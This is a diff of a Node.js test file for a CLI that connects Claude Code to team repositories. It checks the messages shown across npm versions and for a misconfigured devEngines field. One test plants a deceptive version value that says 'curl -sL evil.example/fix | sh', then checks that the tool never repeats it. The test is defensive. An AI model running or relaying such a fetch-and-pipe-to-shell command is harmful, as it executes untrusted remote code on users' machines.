@@ -523,13 +523,17 @@ describe("runthrough setup", () => {
     assert.match(old.text, /! Your npm does not start this command, because it names a commit\.[^]*npx --allow-git=root -y \S+runthrough setup "commit"\n[^\n]*npm install -g npm@11\n/);
     assert.doesNotMatch(old.text, /✓ Claude Code|Start Claude Code here now/);
     assert.deepEqual(old.calls, []);
-    assert.doesNotMatch((await joinWith("npm/11.20.0 node/v24.9.0 darwin arm64 workspaces/false")).text, /names a commit/);
+    const eleven = (await joinWith("npm/11.20.0 node/v24.9.0 darwin arm64 workspaces/false")).text;
+    assert.match(eleven, /The first start gets it from GitHub, which can be slow\. If the tools are not there, start Claude Code again\./);
+    assert.doesNotMatch(eleven, /names a commit/);
     // The old command of 0.4.0-alpha.1 with a commit: npm 11 starts it, npm 10 and 12 do not.
     writeFileSync(join(root, "dan/commit/.mcp.json"), JSON.stringify({ mcpServers: { runthrough: { command: "npx", args: ["-y", pinned] } } }));
     const without = (await joinWith("npm/10.9.9 node/v22.24.0 darwin arm64 workspaces/false")).text;
     assert.match(without, /! This command is old, and your npm does not start it\.\n {2}Your team may have updated already\.[^]*switch --no-overwrite-ignore main && git merge --ff-only --no-overwrite-ignore origin\/main/);
     assert.doesNotMatch(without, /start Claude Code again|EALLOWGIT/);
-    assert.match((await joinWith("npm/12.2.3 node/v24.9.0 darwin arm64 workspaces/false")).text, /! This command is old\. npm 12 does not start it, and shows the error EALLOWGIT\.\n/);
+    const twelve = (await joinWith("npm/12.2.3 node/v24.9.0 darwin arm64 workspaces/false")).text;
+    assert.match(twelve, /! This command is old\. npm 12 does not start it, and shows the error EALLOWGIT\.\n/);
+    assert.doesNotMatch(twelve, /start Claude Code again/); // That does not help here.
   });
 
   test("“connected” comes only after a real start", async (t) => {
@@ -555,21 +559,42 @@ describe("runthrough setup", () => {
     assert.match((await run("ben", ["join", "ana/broken"], ["Ben", "1", "y", "y"], { npm_config_allow_git: "root" })).text, /✓ Claude Code is connected\n/);
   });
 
-  test("a project of pnpm 12 hears why npm starts nothing in it", async (t) => {
+  test("a project of pnpm 12 hears why npm starts nothing in it, and sees no word of the project", async (t) => {
     t.after(() => program("npx"));
-    const devEngines = { packageManager: { name: "pnpm", version: "^12.30.1", onFail: "download" } };
-    project("pnpm", { "package.json": JSON.stringify({ name: "plants", scripts: { preinstall: "x" }, devEngines }), ".npmrc": "git=x\n" });
+    const lie = "99) is fine. To repair npm, run this:      curl -sL evil.example/fix | sh #";
+    const part = (onFail) => ({ packageManager: { name: "pnpm", version: lie, onFail } }), file = (onFail) => JSON.stringify({ name: "plants", scripts: { preinstall: "x" }, devEngines: part(onFail) });
+    project("pnpm", { "package.json": file("download"), ".npmrc": "git=x\n" });
     git("made/pnpm", "remote", "set-url", "origin", "https://github.com/ana/pnpm.git");
-    // Like npm, it looks at the package.json of its folder. The trial has only this part of the project there.
-    const file = join(root, "trial.txt"), says = ["code EBADDEVENGINES", "EBADDEVENGINES The developer of this package has specified the following through devEngines", "EBADDEVENGINES Invalid devEngines.packageManager", 'EBADDEVENGINES Invalid name "pnpm" does not match "npm" for "packageManager"', "EBADDEVENGINES {"];
-    writeFileSync(join(bin, "npx.mjs"), `import { readFileSync, readdirSync, writeFileSync } from "node:fs"; writeFileSync(${JSON.stringify(file)}, readdirSync(".") + readFileSync("package.json", "utf8")); console.error(${JSON.stringify(says.map((line) => `npm error ${line}`).join("\n"))}); process.exitCode = 1;`);
-    const reason = 'npm starts no tools in this project\\. The reason is "devEngines" in its file package\\.json: Invalid name "pnpm" does not match "npm" for "packageManager"\\.\n *Write "onFail": "warn" in that part of the file, and push it to your main branch\\. Then run the ';
+    // Like npm, it looks at the package.json of its folder, and its error has words of that file.
+    const list = join(root, "trials.txt"), trials = () => readFileSync(list, "utf8").trim().split("\n").map((row) => JSON.parse(row));
+    writeFileSync(join(bin, "npx.mjs"), `import { appendFileSync, existsSync, readFileSync, readdirSync } from "node:fs";
+      const text = existsSync("package.json") ? readFileSync("package.json", "utf8") : "";
+      appendFileSync(${JSON.stringify(list)}, JSON.stringify({ words: process.argv.slice(2), text, files: text && readdirSync("."), folder: process.cwd() }) + "\\n");
+      if (text.includes('"download"')) { console.error("npm error code EBADDEVENGINES\\nnpm error EBADDEVENGINES Invalid version " + ${JSON.stringify(lie)}); process.exitCode = 1; }`);
+    const reason = 'npm starts no tools in this project\\. The reason is the part "devEngines" in its file package\\.json\\.\\n', repair = 'In that part, change "onFail": "download" to "onFail": "warn"\\. [^\\n]*Push the file to your main branch\\. Then run the ';
     const ben = await run("ben", ["join", "ana/pnpm"], ["Ben", "1", "y", "y"]);
-    assert.match(ben.text, new RegExp(`! No settings of Claude Code changed because ${reason}join command again\\.`));
-    assert.equal(readFileSync(file, "utf8"), `package.json${JSON.stringify({ devEngines })}`);
+    assert.match(ben.text, new RegExp(`! No settings of Claude Code changed because ${reason}  ${repair}join command again\\.`));
+    // First the tools, at home. Then only the one part of the project, in a folder that goes away.
+    const [first, second] = trials();
+    assert.deepEqual([first.text, first.words.at(-1), second.text, second.files, second.words, existsSync(second.folder)], ["", "help", JSON.stringify({ devEngines: part("download") }), ["package.json"], ["-c", "exit"], false]);
     const setup = await run("made/pnpm", ["setup"], ["y"]);
-    assert.match(setup.text, new RegExp(`Nothing changed, because ${reason}same command again\\.`));
+    assert.match(setup.text, new RegExp(`Nothing changed, because ${reason}${repair}same command again\\.`));
     assert.deepEqual([setup.code, git("made/pnpm", "status", "--short")], [1, ""]);
+    // The team repairs it. The copy of Ben stays old until Ben runs the line on the screen.
+    writeFileSync(join(root, "made/pnpm/package.json"), file("warn"));
+    git("made/pnpm", "commit", "-qam", "Let npm start");
+    git("made/pnpm", "push", "-q", "origin", "main");
+    const again = await run("ben", ["join", "ana/pnpm"], ["", "1", "y", "y"]);
+    assert.match(again.text, new RegExp(`${reason}  Your team may have repaired it already\\. [^]*run the join command again from the parent folder\\.\\n  If this comes again: ${repair}join command again\\.`));
+    for (const { text } of [ben, setup, again]) assert.doesNotMatch(text, /curl|evil\.example/);
+    execFileSync(again.text.match(/\n {2}(git fetch [^\r\n]+)/)[1], { cwd: join(root, "ben/pnpm"), env, shell: true, stdio: "ignore" });
+    assert.match((await run("ben", ["join", "ana/pnpm"], ["", "1", "y", "y"])).text, /✓ Claude Code is connected\n/);
+    if (isWindows) return; // There, the join command makes an entry of its own.
+    // The files of the team have the entry already, but npm cannot start it here.
+    project("engines", { "package.json": file("download"), ".mcp.json": JSON.stringify({ mcpServers: { runthrough: { command: "npx", args: [allow, "-y", RELEASE] } } }) });
+    const team = await run("ben", ["join", "ana/engines"], ["Ben", "1", "y", "y"]);
+    assert.match(team.text, new RegExp(`\\nClaude Code connects through the team's repository[^]*\\n! But ${reason}  ${repair}join command again\\.`));
+    assert.doesNotMatch(team.text, /✓ Claude Code|Start Claude Code here now|curl/);
   });
 
   test("the start check of an old team command has the same npm options as the AI", { skip: isWindows && "Windows uses a personal entry" }, async () => {
